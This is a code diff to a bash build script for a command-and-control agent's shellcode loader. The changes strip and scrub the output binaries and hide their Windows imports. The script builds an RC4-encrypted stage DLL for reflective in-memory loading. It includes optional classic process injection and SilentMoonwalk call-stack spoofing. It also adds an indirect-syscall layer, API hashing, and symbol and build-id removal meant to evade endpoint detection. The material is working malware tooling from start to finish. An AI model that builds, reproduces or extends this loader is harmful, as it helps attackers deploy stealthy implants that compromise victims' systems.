@@ -25,6 +25,28 @@
 set -euo pipefail
 
 SCRIPT_DIR="$(cd "$(dirname "${BASH_SOURCE[0]}")" && pwd)"
+C2_SRC="$SCRIPT_DIR/../../c_agent"
+C2_WIN="$C2_SRC/src/platform/windows"
+C2_INCLUDE="$C2_SRC/include"
+ZIG_BIN="$(command -v zig)"
+
+# Release image policy mirrors the C agent: size-first code, no compiler
+# ident, no unwind tables or stack protector, one section per function/data so
+# the linker can drop unreachable code, stripped symbols, and no PE build-id.
+# The scrub step removes the .buildid section the optimized driver link leaves.
+RELEASE_CFLAGS="-Os -DNDEBUG -fno-builtin -fno-ident -ffunction-sections -fdata-sections -fno-asynchronous-unwind-tables -fno-unwind-tables -fno-stack-protector -Wno-macro-redefined -Wno-#warnings"
+RELEASE_LDFLAGS="-Wl,--gc-sections -Wl,-s"
+
+# zig's driver adds /Brepro for optimized PE links, which leaves a .buildid
+# section even with -Wl,-s. Clear its name/data and the debug directory after
+# linking. objcopy is deliberately not used: its PE section removal produces
+# images Windows rejects as invalid.
+strip_image() {
+	local file="$1"
+	if [[ -n "${PACK_OUT:-}" && -x "./$PACK_OUT" ]]; then
+		"./$PACK_OUT" scrub "$file" || true
+	fi
+}
 
 # ---- parameters (defaults mirror config.json) ----
 SHELLCODE=""
@@ -366,9 +388,17 @@ cp "$SCRIPT_DIR"/loader.c "$SCRIPT_DIR"/selfload.c "$SCRIPT_DIR"/stager.c "$SCRI
 	"$SCRIPT_DIR"/reflect.c "$SCRIPT_DIR"/reflect.h \
 	"$SCRIPT_DIR"/stage_abi.h "$SCRIPT_DIR"/stage_data.h \
 	"$SCRIPT_DIR"/pack.c "$SCRIPT_DIR"/config.h \
+	"$SCRIPT_DIR"/winapi.c "$SCRIPT_DIR"/winapi.h \
+	"$SCRIPT_DIR"/winapi_types.h "$SCRIPT_DIR"/wl_hashes.h \
+	"$SCRIPT_DIR"/wide.h "$SCRIPT_DIR"/loader_compat.c \
 	"$SCRIPT_DIR"/../../c_agent/src/freestanding/rc4.c \
 	"$SCRIPT_DIR"/../common/ntsys.c "$SCRIPT_DIR"/../common/ntsys.h \
 	"$BUILDDIR"/
+cp "$C2_WIN"/api.c "$C2_WIN"/api.h "$C2_WIN"/api_hash.h \
+	"$C2_WIN"/api_registry.h "$C2_WIN"/ndll.c "$C2_WIN"/ndll.h \
+	"$C2_WIN"/pe_export.c "$C2_WIN"/pe_export.h "$C2_WIN"/crt.c \
+	"$C2_WIN"/crt_format.c "$C2_WIN"/crt_format.h "$C2_WIN"/syscall.c \
+	"$C2_WIN"/syscall_amd64.S "$BUILDDIR"/
 # rc4.c includes its header as "util/rc4.h" (the c_agent util/ layout), so
 # keep that path here too.
 mkdir -p "$BUILDDIR/util"
@@ -414,6 +444,36 @@ fi
 
 cd "$BUILDDIR"
 
+# ---- shared freestanding C runtime and indirect-syscall layer ----
+# Loader sources use the c_agent CRT/API/syscall objects, so no import
+# library is linked and no kernel32/ntdll import descriptor is emitted.
+C2_CFLAGS="$RELEASE_CFLAGS -D_errno=crt_errno -fno-builtin -Wno-inconsistent-dllimport -I. -I$C2_INCLUDE"
+C2_OBJS=""
+for c2_src in api.c ndll.c pe_export.c crt.c crt_format.c syscall.c; do
+	c2_obj="${c2_src%.c}.o"
+	"${CC_CMD[@]}" $C2_CFLAGS -c "$c2_src" -o "$c2_obj"
+	C2_OBJS="$C2_OBJS $c2_obj"
+done
+if [[ "$ARCH" == x64 || "$ARCH" == amd64 ]]; then
+	"${CC_CMD[@]}" -c syscall_amd64.S -o syscall_amd64.o
+	C2_OBJS="$C2_OBJS syscall_amd64.o"
+fi
+"${CC_CMD[@]}" $C2_CFLAGS -c winapi.c -o winapi.o
+"${CC_CMD[@]}" $C2_CFLAGS -c loader_compat.c -o loader_compat.o
+C2_OBJS="$C2_OBJS winapi.o loader_compat.o"
+
+link_pe() {
+	local out="$1" subsystem="$2" entry="$3" dll="$4"
+	shift 4
+	local machine="AMD64"
+	[[ "$ARCH" == x86 || "$ARCH" == 386 ]] && machine="X86"
+	local dll_flag=()
+	[[ "$dll" == 1 ]] && dll_flag=(-DLL -EXPORT:Run)
+	"$ZIG_BIN" lld-link -lldmingw -NOLOGO -NODEFAULTLIB -MACHINE:"$machine" \
+		-STACK:1048576 -TIMESTAMP:0 -NOIMPLIB -SUBSYSTEM:"$subsystem" \
+		-ENTRY:"$entry" "${dll_flag[@]}" -OUT:"$out" "$@" $C2_OBJS
+}
+
 # ---- RC4-encrypt the blob + write key.bin (host-native helper) ----
 # MinGW's gcc driver appends .exe to extension-less -o names, so pick the
 # actual binary name instead of assuming ./pack.
@@ -455,16 +515,16 @@ EOF
 	} >stage_data.S
 
 	"${CC_CMD[@]}" -c stage_data.S -o stage_data.o
-	"${CC_CMD[@]}" -O2 -Wall -Wextra -DUNICODE -D_UNICODE \
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -DUNICODE -D_UNICODE \
 		-DWINVER=0x0601 -D_WIN32_WINNT=0x0601 -I. -c selfload.c -o selfload.o
-	"${CC_CMD[@]}" -O2 -Wall -Wextra -c rc4.c -o rc4.o
-	"${CC_CMD[@]}" -O2 -s -Wl,--nxcompat -o loader_out.exe \
-		selfload.o rc4.o stage_data.o
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -c rc4.c -o rc4.o
+	link_pe loader_out.exe CONSOLE main 0 selfload.o rc4.o stage_data.o
 
 	if [[ ! -s loader_out.exe ]]; then
 		echo "[-] link produced an empty output" >&2
 		exit 1
 	fi
+	strip_image loader_out.exe
 	magic="$(head -c 2 loader_out.exe | od -An -tx1 | tr -d ' \n')"
 	if [[ "$magic" != "4d5a" ]]; then
 		echo "[-] output is not a PE ($magic)" >&2
@@ -486,21 +546,20 @@ INJECT_FLAG=""
 [[ "$INJECT" == ct ]] && INJECT_FLAG="-DCLASSIC_INJECT"
 
 # ---- build the stage DLL (the real loader, mapped only in memory) ----
-"${CC_CMD[@]}" -O2 -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} $INJECT_FLAG $STAGE_SERVICE_FLAG \
+"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} $INJECT_FLAG $STAGE_SERVICE_FLAG \
 	-DUNICODE -D_UNICODE -DWINVER=0x0601 -D_WIN32_WINNT=0x0601 $SMW_FLAG \
 	-I. -c loader.c -o loader_stage.o
-"${CC_CMD[@]}" -O2 -Wall -Wextra $SMW_FLAG -I. -c ntsys.c -o ntsys.o
-"${CC_CMD[@]}" -O2 -Wall -Wextra -c rc4.c -o rc4.o
+"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra $SMW_FLAG -I. -c ntsys.c -o ntsys.o
+"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -c rc4.c -o rc4.o
 STAGE_OBJS="loader_stage.o rc4.o ntsys.o"
 if [[ -n "$SMW_FLAG" ]]; then
-	"${CC_CMD[@]}" -O2 -Wall -Wextra -I. -c smw/SilentMoonwalk.c -o smw/SilentMoonwalk.o
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -DSMW_USE_NDLL -I. -c smw/SilentMoonwalk.c -o smw/SilentMoonwalk.o
 	nasm -f "$NASM_FORMAT" smw/DesyncSpoofer.asm -o smw/DesyncSpoofer.o
 	STAGE_OBJS="$STAGE_OBJS smw/SilentMoonwalk.o smw/DesyncSpoofer.o"
 fi
-# --dynamicbase keeps the base relocation table; the reflective loader needs
-# it to map the DLL away from its preferred base.
-"${CC_CMD[@]}" -O2 -s -shared -Wl,--dynamicbase -Wl,--nxcompat -o stage.dll \
-	$STAGE_OBJS -ladvapi32 -lshell32
+# -DLL keeps the base relocation table; the reflective loader needs it to
+# map the stage away from its preferred base.
+link_pe stage.dll WINDOWS DllMainCRTStartup 1 $STAGE_OBJS
 
 if [[ ! -s stage.dll ]]; then
 	echo "[-] stage DLL link produced an empty output" >&2
@@ -510,6 +569,7 @@ if [[ "$(head -c 2 stage.dll | od -An -tx1 | tr -d ' \n')" != "4d5a" ]]; then
 	echo "[-] stage DLL is not a PE" >&2
 	exit 1
 fi
+strip_image stage.dll
 
 # ---- RC4-encrypt the stage DLL (fresh random key per build) ----
 ./"$PACK_OUT" stage.dll stage.bin stage_key.bin
@@ -557,21 +617,20 @@ EOF
 "${CC_CMD[@]}" -c stage_data.S -o stage_data.o
 
 # ---- build the host container ----
-"${CC_CMD[@]}" -O2 -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c bootstrap.c -o bootstrap.o
-"${CC_CMD[@]}" -O2 -Wall -Wextra -c reflect.c -o reflect.o
-"${CC_CMD[@]}" -O2 -Wall -Wextra -c rc4.c -o rc4_host.o
+"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c bootstrap.c -o bootstrap.o
+"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c reflect.c -o reflect.o
+"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra -c rc4.c -o rc4_host.o
 
 HOST_OBJS="bootstrap.o reflect.o rc4_host.o stage_data.o"
 if [[ "$FORMAT" == dll ]]; then
-	"${CC_CMD[@]}" -O2 -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c dllhost.c -o host.o
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -c dllhost.c -o host.o
 	# --dynamicbase lets the DLL relocate when mapped in memory.
-	"${CC_CMD[@]}" -O2 -s -shared -Wl,--dynamicbase -Wl,--nxcompat -o loader_out.dll \
-		host.o $HOST_OBJS -lshell32
+	link_pe loader_out.dll WINDOWS DllMainCRTStartup 1 host.o $HOST_OBJS
 	BUILT="loader_out.dll"
 else
-	"${CC_CMD[@]}" -O2 -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -DUNICODE -D_UNICODE \
+	"${CC_CMD[@]}" $RELEASE_CFLAGS -Wall -Wextra ${DEBUG_FLAG:+-DDEBUG} -DUNICODE -D_UNICODE \
 		-DWINVER=0x0601 -D_WIN32_WINNT=0x0601 -c stager.c -o host.o
-	"${CC_CMD[@]}" -O2 -s -o loader_out.exe host.o $HOST_OBJS -lshell32
+	link_pe loader_out.exe CONSOLE main 0 host.o $HOST_OBJS
 	BUILT="loader_out.exe"
 fi
 
@@ -585,6 +644,7 @@ if [[ "$magic" != "4d5a" ]]; then
 	echo "[-] output is not a PE ($magic)" >&2
 	exit 1
 fi
+strip_image "$BUILT"
 
 cp "$BUILT" "$OUTPUT_ABS"
 SIZE="$(wc -c <"$OUTPUT_ABS" | tr -d '[:space:]')"
